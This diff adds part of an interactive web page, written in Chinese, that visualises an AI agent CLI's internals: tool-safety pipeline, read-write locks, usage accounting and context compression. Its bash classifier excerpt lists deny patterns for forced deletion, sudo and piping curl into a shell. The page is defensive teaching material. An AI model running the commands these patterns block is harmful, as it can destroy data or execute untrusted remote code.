+              [194, '}']
+            ],
+            notes: [
+              { type: 'info', text: '滑动窗口大小为 30；演示阈值：警告=5、严重=8、全局熔断=10。只有 resultHash 也连续相同时才算“无进展连击”。' }
+            ]
+          }
+        ]
+      },
+      {
+        id: 5,
+        short: '06 安全执行管线',
+        title: '阶段 6：v0.17 核心 — 工具 5 级安全与并发执行管线',
+        subtitle: 'src/tools/registry.ts · bash-classifier.ts · hook.ts · 拦截/审计/读写锁/执行/改写输出',
+        nodes: ['sec-bash', 'sec-prehook', 'sec-exec', 'sec-posthook'],
+        doneNodes: ['boot-registry', 'boot-knowledge', 'boot-plugins', 'cli-ask', 'cmd-dispatch', 'prompt-builder', 'pre-defense', 'role-filter', 'stream-llm', 'loop-detect'],
+        edges: ['edge-llm-sec', 'edge-sec-1-2', 'edge-sec-2-3', 'edge-sec-3-4', 'edge-sec-back'],
+        zone: 'zone-security',
+        packetPath: 'edge-llm-sec',
+        packetText: '5 级安全执行管线',
+        summary: '当模型发起 tool-call，AI SDK 执行 ToolRegistry.toAISDKFormat() 包装后的 execute(input)，依次穿越 5 道关卡：① Bash 风险分类器（拦截 12 类高危命令，告警 10 类中危命令）；② Pre-Tool Hooks（支持 block 阻断、modify 改写入参、审计日志）；③ 异步读写锁（只读并发共享锁，写入/bash 独占串行锁）；④ 实际执行 + Head/Tail 60/40 截断；⑤ Post-Tool Hooks（如 bash-timestamp 给输出加时间戳）+ finally 释放锁唤醒队列。',
+        highlights: [
+          '读写锁设计：多个 read_file / grep / rag_search 可并行持有共享锁；write_file / bash 必须等待所有共享锁清零后独占执行',
+          'Hook 异常隔离：HookPipeline 内部对每个 hook 做 try/catch，单个 Hook 报错不会导致整条工具调用崩溃',
+          '源码排雷提示：registry.ts 第 115 行写了 if (toolName === "bash" && input?.commands)，而 bashTool 参数名为 command（单数），修成 input?.command 即可让分类器在所有真实调用中稳定触发！'
+        ],
+        state: {
+          role: 'owner / full',
+          tools: '14 active (正在执行工具)',
+          budgetUsed: 0,
+          contextTokens: 1380,
+          cacheHit: '工具管线执行中',
+          pipes: ['coreRules', 'toolGuide', 'deferredTools', 'memoryContext', 'ragContext', 'skillContext', 'sessionContext'],
+          console: [
+            '  [1. Bash Classifier] classifyBashCommand() 检测命令风险等级',
+            '  [2. Pre-Hook] hookPipeline.runPre(toolName, input) → audit-log',
+            '  [3. RWLock] acquireExclusive() / acquireConcurrent()',
+            '  [4. Execute] executeFn(input) → truncateResult(text, 3000)',
+            '  [5. Post-Hook] hookPipeline.runPost() → bash-timestamp 改写输出',
+            '  [Finally] releaseLock() + drainQueue()'
+          ]
+        },
+        files: [
+          {
+            label: 'src/tools/registry.ts',
+            range: 'L113–L164',
+            lines: [
+              [113, 'execute: async (input: any) => {'],
+              [115, '  if (toolName === "bash" && input?.commands) { // 💡注意: bashTool 参数是 command', 'hl-danger'],
+              [116, '    const risk = classifyBashCommand(input.command);', 'hl-danger'],
+              [117, '    if (risk.level === "dangerous") return `[拒绝执行] 检测到危险操作: ${risk.reason}`;', 'hl-danger'],
+              [120, '    if (risk.level === "moderate") console.log(`  [安全] ⚠ ${risk.reason}`);'],
+              [123, '  }'],
+              [126, '  if (hookPipeline) { // Pre-Tool Hooks'],
+              [127, '    const preResult = await hookPipeline.runPre(toolName, input);', 'hl-warn'],
+              [128, '    if (preResult.action === "block") return `[Hook 拦截] ${preResult.reason}`;', 'hl-danger'],
+              [131, '    if (preResult.action === "modify") input = preResult.modifiedInput;', 'hl-warn'],
+              [134, '  }'],
+              [136, '  if (isSafe) await registry.acquireConcurrent(); else await registry.acquireExclusive();', 'hl'],
+              [141, '  try {'],
+              [142, '    const raw = await executeFn(input);', 'hl-success'],
+              [146, '    let output = truncateResult(text, maxChars); // 60% Head / 40% Tail'],
+              [149, '    if (hookPipeline) { // Post-Tool Hooks'],
+              [150, '      const postResult = await hookPipeline.runPost(toolName, input, output);', 'hl-warn'],
+              [152, '      output = String(postResult.modifiedOutput);'],
+              [154, '    }'],
+              [156, '    return output;'],
+              [157, '  } finally {'],
+              [158, '    if (isSafe) registry.releaseConcurrent(); else registry.releaseExclusive();', 'hl'],
+              [163, '  }'],
+              [164, '}']
+            ],
+            notes: [
+              { type: 'danger', text: '真实源码细节提醒：src/tools/registry.ts:115 的条件写了 input?.commands（复数），而 shell-tools.ts 定义的参数名是 command（单数），所以这里是个很值得关注的小 bug（同时 hook.ts:54 runPre 末尾若前面有 modify 也应返回 modifiedInput: currentInput）。' },
+              { type: 'info', text: '把锁放在 try / finally 块里确保即使工具抛异常，锁也必定释放并 drainQueue() 唤醒等待协程，不会死锁。' }
+            ]
+          },
+          {
+            label: 'src/security/bash-classifier.ts',
+            range: 'L8–L53',
+            lines: [
+              [8, 'const DANGEROUS_PATTERNS = ['],
+              [10, '  { pattern: /\\brm\\s+(-[a-zA-Z]*f[a-zA-Z]*\\s+|.*-rf\\b|.*--force)/, reason: "强制删除文件" },', 'hl-danger'],
+              [14, '  { pattern: /\\bsudo\\b/, reason: "提权操作" },', 'hl-danger'],
+              [20, '  { pattern: /\\bcurl\\b.*\\|\\s*(ba)?sh/, reason: "远程脚本执行" },', 'hl-danger'],
+              [24, ']; // 共 12 条高危规则'],
+              [26, 'const MODERATE_PATTERNS = [ // 共 10 条中危规则 (rm/mv/chmod/kill/git push/docker rm...)'],
+              [39, 'export function classifyBashCommand(command: string): ClassifyResult {'],
+              [40, '  for (const { pattern, reason } of DANGEROUS_PATTERNS) if (pattern.test(command)) return { level: "dangerous", reason };', 'hl-danger'],
+              [46, '  for (const { pattern, reason } of MODERATE_PATTERNS)  if (pattern.test(command)) return { level: "moderate", reason };', 'hl-warn'],
+              [52, '  return { level: "safe" };', 'hl-success'],
+              [53, '}']
+            ],
+            notes: [
+              { type: 'info', text: '纯正则同步分类，零延迟、零 LLM 费用；先检高危再检中危，兜底 safe。可以在「权限与 Hook 沙盒」Tab 亲自测试任意命令！' }
+            ]
+          },
+          {
+            label: 'src/security/hook.ts',
+            range: 'L32–L78',
+            lines: [
+              [32, 'async runPre(toolName: string, input: unknown): Promise<HookResult> {'],
+              [35, '  for (const hook of this.preHooks) {'],
+              [37, '    const result = await hook.fn(toolName, currentInput);'],
+              [38, '    if (result.action === "block") return result; // 短路拦截', 'hl-danger'],
+              [44, '    if (result.action === "modify" && result.modifiedInput !== undefined) currentInput = result.modifiedInput;', 'hl-warn'],
+              [52, '  }'],
+              [54, '  return { action: "allow" };'],
+              [55, '}'],
+              [57, 'async runPost(toolName: string, input: unknown, output: unknown): Promise<HookResult> {'],
+              [64, '  for (const hook of this.postHooks) {'],
+              [66, '    const result = await hook.fn(toolName, input, currentOutput);'],
+              [67, '    if (result.action === "modify" && result.modifiedOutput !== undefined) currentOutput = result.modifiedOutput;', 'hl-success'],
+              [75, '  }'],
+              [77, '  return { action: "allow", modifiedOutput: currentOutput };'],
+              [78, '}']
+            ],
+            notes: [
+              { type: 'info', text: 'Pre-Hook 是链式短路管线（任一 block 立即终止）；Post-Hook 是顺序转换管线，后一个 Hook 收到的是前一个修改后的 currentOutput。' }
+            ]
+          }
+        ]
+      },
+      {
+        id: 6,
+        short: '07 记账与停止判定',
+        title: '阶段 7：步后写回、Prompt Cache 核算与循环终止判定',
+        subtitle: 'src/agent/loop.ts · src/usage/tracker.ts · 精确校准 Token 与成本落盘',
+        nodes: ['usage-tracker'],
+        doneNodes: ['boot-registry', 'boot-knowledge', 'boot-plugins', 'cli-ask', 'cmd-dispatch', 'prompt-builder', 'pre-defense', 'role-filter', 'stream-llm', 'loop-detect', 'sec-bash', 'sec-prehook', 'sec-exec', 'sec-posthook'],
+        edges: ['edge-loop-usage', 'edge-loop-next'],
+        zone: 'zone-post',
+        packetPath: 'edge-loop-usage',
+        packetText: 'usage + cacheHit',
+        summary: '单步流结束后，将 stepResponse.messages 写入 messages[] 并同步登记时间戳；用 API 返回的真实 inputTokens 校准 TokenTracker；通过 normalizeUsage() 兼容 AI SDK v7 的 inputTokenDetails 细分字段，查 PRICE_TABLE 计算单步费用与 Prompt Cache 节省金额并追加写入 .usage/today.jsonl；最后检查 budget (320K) 与 hasToolCall：若无工具调用则本轮结束，否则进入 Step + 1。',
+        highlights: [
+          'TokenTracker.updateFromAPI(inp)：用服务端精确 Token 覆盖本地估算误差，清零 pendingChars',
+          'AI SDK v7 规范化：优先读 usage.inputTokenDetails.{noCacheTokens, cacheReadTokens, cacheWriteTokens}，向下兼容 v5/v6 与各厂商原始字段',
+          '三类停止条件：shouldBreak（循环熔断）/ budget.used > 320,000（预算耗尽）/ !hasToolCall（正常回答完毕）/ step >= 30'
+        ],
+        state: {
+          role: 'owner / full',
+          tools: '14 active',
+          budgetUsed: 4280,
+          contextTokens: 1940,
+          cacheHit: '78% (节省 $0.0012)',
+          pipes: ['coreRules', 'toolGuide', 'deferredTools', 'memoryContext', 'ragContext', 'skillContext', 'sessionContext'],
+          console: [
+            '  [TokenTracker] updateFromAPI(1820) 校准完成',
+            '  [Cache 命中] 读取: 1420 tokens (78%), 写入: 0 tokens, 未命中: 400 tokens, 本步费用: $0.000842',
+            '  [UsageTracker] append → .usage/today.jsonl',
+            '  [Token] 4280/320000 (1%)',
+            '  → 若 hasToolCall=true 则继续 Step 2；若 false 则跳出 agentLoop()'
+          ]
+        },
+        files: [
+          {
+            label: 'src/agent/loop.ts',
+            range: 'L161–L214',
+            lines: [
+              [161, 'const now = Date.now();'],
+              [162, 'for (const msg of stepResponse!.messages) {'],
+              [163, '  messages.push(msg); contextOpts?.timestamps?.set(messages.length - 1, now);', 'hl'],
+              [165, '}'],
+              [168, 'const inp = stepUsage.inputTokens ?? 0; const out = stepUsage.outputTokens ?? 0;'],
+              [170, 'if (contextOpts?.tracker && inp > 0) contextOpts.tracker.updateFromAPI(inp);', 'hl-success'],
+              [175, 'if (contextOpts?.usageTracker) {'],
+              [176, '  const normalized = normalizeUsage({ ...stepUsage, providerMetadata: stepProviderMetadata });', 'hl'],
+              [180, '  const record = contextOpts.usageTracker.record(model?.modelId ?? "mock-model", normalized);', 'hl'],
+              [197, '}'],
+              [200, 'budget.used += inp + out;'],
+              [203, 'if (budget.used > budget.limit) { console.log("[Token 预算耗尽，强制停止]"); break; }', 'hl-danger'],
+              [208, 'if (!hasToolCall) { if (fullText) console.log(); break; }', 'hl-success'],
+              [213, 'console.log("  → 继续下一步...");']
+            ],
+            notes: [
+              { type: 'info', text: 'budget 对象由 src/index.ts 持有并在多轮对话间持续累计，保护用户不会因为失控的多轮工具调用产生天价账单。' }
+            ]
+          },
+          {
+            label: 'src/usage/tracker.ts',
+            range: 'L134–L167',
+            lines: [
+              [134, 'export function normalizeUsage(usage: any): StepUsage {'],
+              [137, '  const details = usage.inputTokenDetails; // AI SDK v7 标准细分结构', 'hl'],
+              [139, '  const cacheRead = details?.cacheReadTokens ?? usage.cachedInputTokens ?? ... ?? 0;', 'hl-success'],
+              [146, '  const cacheWrite = details?.cacheWriteTokens ?? usage.cacheCreationInputTokens ?? ... ?? 0;'],
+              [154, '  if (details?.noCacheTokens != null) inputTokens = details.noCacheTokens;', 'hl'],
+              [157, '  else { inputTokens = usage.inputTokens ?? 0; if (cacheRead && inputTokens >= cacheRead) inputTokens -= cacheRead; }'],
+              [161, '  return { inputTokens: Math.max(0, inputTokens), outputTokens: usage.outputTokens ?? 0, cacheReadTokens: cacheRead, cacheWriteTokens: cacheWrite };'],
+              [167, '}']
+            ],
+            notes: [
+              { type: 'info', text: 'PRICE_TABLE 内置 Claude 5.5、GPT-6.2、Gemini 4、DeepSeek V4、Qwen4、Kimi K3、Doubao Seed 2.1 与 mock-model 价格，支持 /usage 查看总省钱比例。' }
+            ]
+          }
+        ]
+      },
+      {
+        id: 7,
+        short: '08 持久化与四级压缩',
+        title: '阶段 8：会话落盘 & 回合后四级漏斗上下文治理',
+        subtitle: 'src/index.ts · src/context/context-pipeline.ts · src/context/compressor.ts',
+        nodes: ['session-store', 'post-funnel'],
+        doneNodes: ['boot-registry', 'boot-knowledge', 'boot-plugins', 'cli-ask', 'cmd-dispatch', 'prompt-builder', 'pre-defense', 'role-filter', 'stream-llm', 'loop-detect', 'sec-bash', 'sec-prehook', 'sec-exec', 'sec-posthook', 'usage-tracker'],
+        edges: ['edge-usage-session', 'edge-usage-funnel', 'edge-funnel-cli'],
+        zone: 'zone-post',
+        packetPath: 'edge-funnel-cli',
+        packetText: '压缩完毕 → ask()',
+        summary: 'agentLoop() 结束后，finally 块立即把本轮所有新增消息 appendAll() 写入 .sessions/default.jsonl（即使异常中断也不丢记录）。紧接着 runPostTurn() 运行四级漏斗上下文治理：先做 0 成本三层防线 → 超阈值先做 Microcompact 清理白名单旧工具输出 → 二次水位仍超限才升级调用 LLM 生成 5 段式结构化摘要，并用 rebaseTimestampsAfterCompaction() 修正下标映射，最后回到 ask() 等待下一轮。',
+        highlights: [
+          '错误现场终身豁免：isErrorToolMessage() 在截断、TTL、Microcompact 全部层级跳过含 error/失败/denied/timeout 的输出',
+          '摘要边界安全对齐：summarize() 向前找到最近的 user 消息作为切割点，绝不把 assistant(tool-call) 和 tool(tool-result) 拆散',
+          'timestamps 下标重建：折叠前 N 条为 1 条 summaryMessage 后，剩余消息下标整体偏移，rebase 函数保证后续 TTL 依然精确'
+        ],
+        state: {
+          role: 'owner / full',
+          tools: '14 active',
+          budgetUsed: 4280,
+          contextTokens: 1240,
+          cacheHit: '78% (回合完成)',
+          pipes: ['coreRules', 'toolGuide', 'deferredTools', 'memoryContext', 'ragContext', 'skillContext', 'sessionContext'],
+          console: [
+            '[SessionStore] finally → store.appendAll(newMessages) 写入 .sessions/default.jsonl',
+            '[PostTurn] handlePostTurnContext():',
+            '  Stage 1: applyDefense() → 截断 + TTL 检查',
+            '  Stage 2: 若 >= 4000 tokens → microcompact(keepRecent=3)',
+            '  Stage 3-4: 仍超限 → summarize() + rebaseTimestampsAfterCompaction()',
+            '[Ready] 回到 ask()，等待下一条 You: 输入'
+          ]
+        },
+        files: [
+          {
+            label: 'src/context/context-pipeline.ts',
+            range: 'L86–L146',
+            lines: [
+              [86, 'export async function handlePostTurnContext(model, messages, state, config) {'],
+              [100, '  // Stage 1: 三层即时防线（截断 + TTL）', 'hl'],
+              [101, '  const defense = applyDefense(messages, state.timestamps, config?.defense);', 'hl'],
+              [109, '  const needsCompaction = afterDefenseTokens >= compactionConfig.triggerTokens || state.tracker.status.needsAction;'],
+              [112, '  if (needsCompaction) {'],
+              [114, '    // Stage 2: Microcompact（清理最近 3 条之外的白名单非错误工具结果）', 'hl-warn'],
+              [115, '    const mc = microcompact(current, compactionConfig.keepRecentToolResults);', 'hl-warn'],
+              [120, '    // Stage 3 & 4: 二次阈值判断，仍超限才升级到 LLM 摘要', 'hl-danger'],
+              [121, '    if (afterMicrocompactTokens >= compactionConfig.triggerTokens) {'],
+              [122, '      const comp = await summarize(model, current, nextSummary, compactionConfig);', 'hl-danger'],
+              [127, '      rebaseTimestampsAfterCompaction(state.timestamps, comp.compressedCount, totalBefore);', 'hl-success'],
+              [129, '    }'],
+              [130, '  }'],
+              [134, '  state.tracker.resetEstimate(finalTokens);'],
+              [136, '  return { messages: current, summary: nextSummary, ... };'],
+              [146, '}']
+            ],
+            notes: [
+              { type: 'info', text: '“漏斗哲学”：先用 0 成本的规则截断、TTL 和数量清理消化大部分膨胀，实在压不下去才花钱调一次 LLM 做结构化摘要。' }
+            ]
+          },
+          {
+            label: 'src/context/compressor.ts',
+            range: 'L134–L190',
+            lines: [
+              [134, 'const splitIdx = Math.max(0, messages.length - keepRecentMessages);'],
+              [137, '// 向前对齐到 user 消息边界，避免拆散 assistant(tool-call) 和 tool(tool-result)', 'hl-warn'],
+              [138, 'let alignedIdx = splitIdx;'],
+              [139, 'while (alignedIdx > 0 && messages[alignedIdx].role !== "user") alignedIdx--;', 'hl-warn'],
+              [145, 'const toCompress = messages.slice(0, alignedIdx);'],
+              [146, 'const toKeep = messages.slice(alignedIdx);'],
+              [178, 'const { text: summary } = await generateText({ model, system: COMPRESS_PROMPT, prompt: userPrompt });', 'hl'],
+              [184, 'const summaryMessage: ModelMessage = { role: "user", content: `[以下是之前对话的压缩摘要]\\n\\n${summary}...` };'],
+              [189, 'const newMessages: ModelMessage[] = [summaryMessage, ...toKeep];', 'hl-success']
+            ],
+            notes: [
+              { type: 'info', text: '摘要严格按 5 个固定小节生成：用户意图、已完成的操作、关键发现、当前状态、需要保留的细节（文件路径/UUID/版本号原样保留）。' }
+            ]
+          }
+        ]
+      }
+    ];
+
+    const ATLAS_ITEMS = [
+      { dir: 'src/index.ts', stage: 0, tag: '总入口', desc: '装配 7 大子系统、注册默认 Hooks、启动 readline REPL 主循环' },
+      { dir: 'src/commands/*', stage: 1, tag: '8 组命令', desc: 'dispatcher + security(/role,/hooks), plugins, skill, dream, memory, rag, context, debug' },
+      { dir: 'src/context/prompt-*.ts', stage: 2, tag: 'Prompt 管道', desc: 'PromptBuilder 7 段管道拼接 + ragContext / memoryContext' },
+      { dir: 'src/security/*', stage: 5, tag: 'v0.17 核心', desc: 'roles.ts 三级权限 · bash-classifier.ts 正则风控 · hook.ts Pre/Post 管线' },
+      { dir: 'src/tools/*', stage: 5, tag: '工具与锁', desc: 'registry.ts (读写锁/截断/Hooks/MCP) + 10 内置工具 + tool_search + MCP 双客户端' },
+      { dir: 'src/agent/*', stage: 4, tag: 'Agent 循环', desc: 'loop.ts (30步流式循环) · retry.ts (指数退避) · loop-detection.ts (3种死循环检测)' },
+      { dir: 'src/context/defense & compressor', stage: 7, tag: '上下文治理', desc: '三层即时防线 + Microcompact + 5段式 LLM Summarize + timestamps 重建' },
+      { dir: 'src/memory · rag · skills · plugins', stage: 0, tag: '四大扩展', desc: 'BM25 Markdown 记忆 · SQLite+vec+FTS5 混合检索 · SKILL.md · PluginManager' },
+      { dir: 'src/usage & src/session', stage: 6, tag: '观测持久化', desc: 'Prompt Cache 费用核算 (.usage/today.jsonl) · 会话追加存储 (.sessions/default.jsonl)' },
+      { dir: 'src/mock-model.ts', stage: 4, tag: '本地仿真', desc: '无 API Key 时模拟流式工具调用与 System+Tools 前缀 Prompt Cache 命中率' }
+    ];
+
+    // =========================================================================
+    // 2. Application State
+    // =========================================================================
+    let currentScenarioIdx = 0;
+    let currentStageIdx = 0;
+    let currentFileIdx = 0;
+    let currentTab = 'code';
+    let isPlaying = false;
+    let playTimer = null;
+    let packetAnimFrame = null;
+
+    // =========================================================================
+    // 3. Lightweight Theme-Safe TypeScript Syntax Highlighter
+    // =========================================================================
+    function escapeHtml(str) {
+      return str.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;');
+    }
+
+    function highlightTS(line) {
+      const escaped = escapeHtml(line);
+      const tokenRe = /(\/\/.*$)|("(?:\\.|[^"\\])*"|'(?:\\.|[^'\\])*'|`(?:\\.|[^`\\])*`)|\b(const|let|var|async|await|function|export|import|return|if|else|for|while|try|catch|finally|break|case|switch|new|class|private|interface|type|throw|of)\b|\b(ToolRegistry|HookPipeline|PromptBuilder|MemoryStore|SqliteVectorStore|SkillLoader|PluginManager|UsageTracker|SessionStore|BudgetState|ModelMessage|CommandContext|Role|DetectionResult|ClassifyResult|HookResult|StepUsage|Promise|boolean|string|number|void)\b|\b(\d+)\b/g;
+      return escaped.replace(tokenRe, (m, cmt, str, kw, ty, num) => {
+        if (cmt) return `<span class="tok-cmt">${cmt}</span>`;
+        if (str) return `<span class="tok-str">${str}</span>`;
+        if (kw) return `<span class="tok-kw">${kw}</span>`;
+        if (ty) return `<span class="tok-type">${ty}</span>`;
+        if (num) return `<span class="tok-num">${num}</span>`;
+        return m;
+      });
+    }
+
+    // =========================================================================
+    // 4. Packet Animation Along SVG Path
+    // =========================================================================
+    function animatePacketAlong(pathId, label, colorVar) {
+      if (packetAnimFrame) cancelAnimationFrame(packetAnimFrame);
+      const pathEl = document.getElementById(pathId);
+      const group = document.getElementById('packetGroup');
+      const bg = document.getElementById('packetBg');
+      const txt = document.getElementById('packetLabel');
+      if (!pathEl || !group) return;
+
+      const totalLen = pathEl.getTotalLength();
+      txt.textContent = label;
+      const boxW = Math.max(88, label.length * 8.6 + 22);
+      bg.setAttribute('width', boxW);
+      bg.setAttribute('x', -boxW / 2);
+      bg.setAttribute('fill', colorVar || 'var(--primary)');
+      group.setAttribute('opacity', '1');
+
+      const duration = 1700;
+      let startTs = null;
+
+      function tick(ts) {
+        if (!startTs) startTs = ts;
+        const progress = ((ts - startTs) % duration) / duration;
+        // Ease in-out
+        const eased = progress < 0.5
+          ? 2 * progress * progress
+          : 1 - Math.pow(-2 * progress + 2, 2) / 2;
+        const pt = pathEl.getPointAtLength(eased * totalLen);
+        group.setAttribute('transform', `translate(${pt.x.toFixed(1)}, ${pt.y.toFixed(1)})`);
+        packetAnimFrame = requestAnimationFrame(tick);
+      }
+      packetAnimFrame = requestAnimationFrame(tick);
+    }
+
+    // =========================================================================
+    // 5. Render Functions
+    // =========================================================================
+    function getEffectiveStage(stageIdx) {
+      const base = STAGES[stageIdx];
+      const sc = SCENARIOS[currentScenarioIdx];
+      const ov = (sc.overrides && sc.overrides[stageIdx]) || {};
+      return { base, sc, ov };
+    }
+
+    function renderScenarioBar() {
+      const bar = document.getElementById('scenarioBar');
+      bar.innerHTML = SCENARIOS.map((sc, idx) => {
+        const active = idx === currentScenarioIdx;
+        return `<button data-sc="${idx}" class="px-2.5 py-1 rounded-lg text-xs font-medium border transition cursor-pointer ${
+          active
+            ? 'bg-[var(--primary)] text-[var(--primary-foreground)] border-[var(--primary)]'
+            : 'bg-[var(--content)] text-[var(--foreground)] border-[var(--border)] hover:border-[var(--primary)]'
+        }">${sc.label}</button>`;
+      }).join('');
+
+      bar.querySelectorAll('button').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          currentScenarioIdx = Number(btn.dataset.sc);
+          renderAll();
+        });
+      });
+    }
+
+    function renderTimelineBar() {
+      const bar = document.getElementById('timelineBar');
+      bar.innerHTML = STAGES.map((st, idx) => {
+        const isCurrent = idx === currentStageIdx;
+        const isPast = idx < currentStageIdx;
+        const cls = isCurrent
+          ? 'bg-[var(--primary)] text-[var(--primary-foreground)] border-[var(--primary)] font-semibold'
+          : isPast
+            ? 'bg-[var(--content)] text-[var(--success)] border-[var(--success)]'
+            : 'bg-[var(--content)] text-[var(--muted-foreground)] border-[var(--border)] hover:text-[var(--foreground)]';
+        return `<button data-stage="${idx}" class="px-2.5 py-1.5 rounded-lg text-xs border transition cursor-pointer shrink-0 ${cls}">${st.short}</button>`;
+      }).join('<span class="text-[var(--muted-foreground)] text-xs select-none">›</span>');
+
+      bar.querySelectorAll('button').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          goToStage(Number(btn.dataset.stage));
+        });
+      });
+    }
+
+    function renderSvgState() {
+      const { base, sc, ov } = getEffectiveStage(currentStageIdx);
+
+      // Update role label inside SVG
+      const roleEl = document.getElementById('svgRolePill');
+      if (roleEl) roleEl.textContent = `当前角色: ${sc.role}`;
+
+      // Reset zones
+      document.querySelectorAll('.zone-box').forEach((z) => z.classList.remove('zone-highlight'));
+      const activeZone = document.getElementById(base.zone);
+      if (activeZone) activeZone.classList.add('zone-highlight');
+
+      // Reset nodes
+      document.querySelectorAll('.node-group').forEach((g) => {
+        g.classList.remove('node-active', 'node-done', 'node-blocked', 'node-warn');
+        const id = g.dataset.node;
+        if (ov.nodeStates && ov.nodeStates[id]) {
+          g.classList.add('node-' + ov.nodeStates[id]);
+        } else if (base.nodes.includes(id)) {
+          g.classList.add('node-active');
+        } else if (base.doneNodes.includes(id)) {
+          g.classList.add('node-done');
+        }
+      });
+
+      // Reset edges
+      const edgeClass = ov.edgeStyle || 'edge-active';
+      const markerMap = {
+        'edge-active': 'url(#arrow-primary)',
+        'edge-active-warn': 'url(#arrow-warn)',
+        'edge-active-danger': 'url(#arrow-danger)',
+        'edge-active-success': 'url(#arrow-success)'
+      };
+      const colorMap = {
+        'edge-active': 'var(--primary)',
+        'edge-active-warn': 'var(--warning)',
+        'edge-active-danger': 'var(--error)',
+        'edge-active-success': 'var(--success)'
+      };
+
+      document.querySelectorAll('#edgesLayer path').forEach((p) => {
+        p.classList.remove('edge-active', 'edge-active-warn', 'edge-active-danger', 'edge-active-success');
+        p.setAttribute('marker-end', 'url(#arrow-muted)');
+      });
+
+      base.edges.forEach((eid) => {
+        const el = document.getElementById(eid);
+        if (el) {
+          el.classList.add(edgeClass);
+          el.setAttribute('marker-end', markerMap[edgeClass] || 'url(#arrow-primary)');
+        }
+      });
+
+      animatePacketAlong(
+        base.packetPath,
+        ov.packet || base.packetText,
+        colorMap[edgeClass] || 'var(--primary)'
+      );
+    }
+
+    function renderNarrative() {
+      const { base, sc, ov } = getEffectiveStage(currentStageIdx);
+      const el = document.getElementById('stageNarrative');
+      el.classList.remove('step-fade');
+      void el.offsetWidth;
+      el.classList.add('step-fade');
+
+      el.innerHTML = `
+        <div class="flex flex-wrap items-center justify-between gap-2">
+          <div>
+            <h3 class="text-sm font-bold m-0 text-[var(--foreground)]">${base.title}</h3>
+            <p class="text-xs font-mono text-[var(--muted-foreground)] m-0 mt-0.5">${base.subtitle}</p>
+          </div>
+          <span class="text-xs px-2 py-0.5 rounded bg-[var(--secondary)] text-[var(--secondary-foreground)] font-medium">
+            场景输入：${escapeHtml(sc.userInput)}
+          </span>
+        </div>
+        <p class="text-xs leading-relaxed text-[var(--foreground)] m-0">${base.summary}</p>
+        <ul class="m-0 pl-4 space-y-1 text-xs text-[var(--muted-foreground)]">
+          ${base.highlights.map((h) => `<li>${h}</li>`).join('')}
+        </ul>
+      `;
+    }
+
+    function renderCodePanel() {
+      const { base } = getEffectiveStage(currentStageIdx);
+      if (currentFileIdx >= base.files.length) currentFileIdx = 0;
+
+      const tabs = document.getElementById('codeFileTabs');
+      tabs.innerHTML = base.files.map((f, idx) => {
+        const active = idx === currentFileIdx;
+        return `<button data-fidx="${idx}" class="px-2.5 py-1 rounded-md text-xs font-mono border transition cursor-pointer ${
+          active
+            ? 'bg-[var(--primary)] text-[var(--primary-foreground)] border-[var(--primary)] font-semibold'
+            : 'bg-[var(--content)] text-[var(--muted-foreground)] border-[var(--border)] hover:text-[var(--foreground)]'
+        }">${f.label}</button>`;
+      }).join('');
+
+      tabs.querySelectorAll('button').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          currentFileIdx = Number(btn.dataset.fidx);
+          renderCodePanel();
+        });
+      });
+
+      const file = base.files[currentFileIdx];
+      document.getElementById('codeFilePath').textContent = file.label;
+      document.getElementById('codeLineRange').textContent = file.range;
+
+      const container = document.getElementById('codeContainer');
+      container.innerHTML = file.lines.map(([num, text, hlClass]) => {
+        return `<div class="code-line ${hlClass || ''}"><span class="code-num">${num}</span><span>${highlightTS(text)}</span></div>`;
+      }).join('');
+
+      const ann = document.getElementById('codeAnnotations');
+      ann.innerHTML = file.notes.map((n) => {
+        const borderCls = n.type === 'danger'
+          ? 'border-[var(--error)]'
+          : n.type === 'warn'
+            ? 'border-[var(--warning)]'
+            : 'border-[var(--primary)]';
+        const icon = n.type === 'danger' ? '🐞' : n.type === 'warn' ? '⚡' : '💡';
+        return `<div class="p-2.5 rounded-lg border-l-4 ${borderCls} bg-[var(--content)] text-xs leading-relaxed text-[var(--foreground)]">
+          <span class="mr-1">${icon}</span>${n.text}
+        </div>`;
+      }).join('');
+    }
+
+    function renderStateInspector() {
+      const { base, sc, ov } = getEffectiveStage(currentStageIdx);
+      const st = base.state;
+
+      document.getElementById('stRole').textContent = `${sc.role} / full`;
+      document.getElementById('stTools').textContent = st.tools;
+
+      const pct = Math.min(100, Math.round((st.budgetUsed / 320000) * 100));
+      document.getElementById('stBudgetText').textContent = `${st.budgetUsed.toLocaleString()} / 320,000 (${pct}%)`;
+      document.getElementById('stBudgetBar').style.width = `${Math.max(4, pct)}%`;
+      document.getElementById('stContextTokens').textContent = `上下文估算: ~${st.contextTokens.toLocaleString()} tokens`;
+      document.getElementById('stCacheHit').textContent = `Prompt Cache: ${st.cacheHit}`;
+
+      const pipesEl = document.getElementById('stPipes');
+      pipesEl.innerHTML = st.pipes.map((p) => {
+        const active = currentStageIdx >= 2;
+        return `<span class="px-2 py-0.5 rounded font-mono text-xs border ${
+          active
+            ? 'border-[var(--success)] text-[var(--success)] bg-[var(--card)]'
+            : 'border-[var(--border)] text-[var(--muted-foreground)]'
+        }">${p} ${active ? 'ON' : 'INIT'}</span>`;
+      }).join('');
+
+      const logs = ov.console || st.console;
+      document.getElementById('stConsole').textContent = logs.join('\n');
+    }
+
+    function renderAtlas() {
+      const grid = document.getElementById('atlasGrid');
+      grid.innerHTML = ATLAS_ITEMS.map((item) => {
+        const active = item.stage === currentStageIdx;
+        return `<button data-stage="${item.stage}" class="text-left p-3 rounded-lg border transition cursor-pointer space-y-1 ${
+          active
+            ? 'border-[var(--primary)] bg-[var(--content)]'
+            : 'border-[var(--card-border)] bg-[var(--content)] hover:border-[var(--primary)]'
+        }">
+          <div class="flex items-center justify-between gap-2">
+            <span class="font-mono text-xs font-bold text-[var(--foreground)] truncate">${item.dir}</span>
+            <span class="text-xs px-1.5 py-0.5 rounded bg-[var(--secondary)] text-[var(--secondary-foreground)] shrink-0">${item.tag}</span>
+          </div>
+          <p class="text-xs text-[var(--muted-foreground)] m-0 leading-snug">${item.desc}</p>
+        </button>`;
+      }).join('');
+
+      grid.querySelectorAll('button').forEach((btn) => {
+        btn.addEventListener('click', () => {
+          goToStage(Number(btn.dataset.stage));
+          window.scrollTo({ top: 0, behavior: 'smooth' });
+        });
+      });
+    }
+
+    function renderTabs() {
+      document.querySelectorAll('.panel-tab').forEach((btn) => {
+        const active = btn.dataset.tab === currentTab;
